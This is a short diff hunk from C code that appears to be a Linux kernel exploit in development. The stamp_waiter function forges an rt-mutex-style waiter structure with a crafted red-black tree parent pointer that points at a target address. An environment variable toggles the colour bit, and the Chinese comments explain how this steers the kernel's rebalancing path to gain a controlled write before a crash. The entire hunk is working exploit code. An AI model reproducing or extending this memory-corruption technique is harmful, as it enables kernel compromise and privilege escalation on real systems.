@@ -1693,7 +1693,8 @@ static void stamp_waiter(void)
         if (!fs || !target || !g_task) { free(fs); return; }
         { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
         /* ---- waiter->tree（bits+0x08 = waiter+0x00）---- */
-        *(uint64_t *)(fs + 0x08) = (target - 8);       /* ★A306: __rb_is_black(pc) = pc&1，1=黑！让它=RED(0) 才跳过 ____rb_erase_color */
+        *(uint64_t *)(fs + 0x08) = (target - 8) | (getenv("G12_FX1_BLACK") ? 1ULL : 0ULL);
+        /* ★A306: __rb_is_black(pc) = pc&1；RED(0) 跳过 ____rb_erase_color，BLACK(1) 会进再平衡（用来换"先写后崩"的时序）*/
         *(uint64_t *)(fs + 0x10) = 0;                  /* rb_right  = 0（child==NULL 的干净路径） */
         *(uint64_t *)(fs + 0x18) = 0;                  /* rb_left   = 0 */
         /* ---- waiter->pi_tree 清空 ---- */
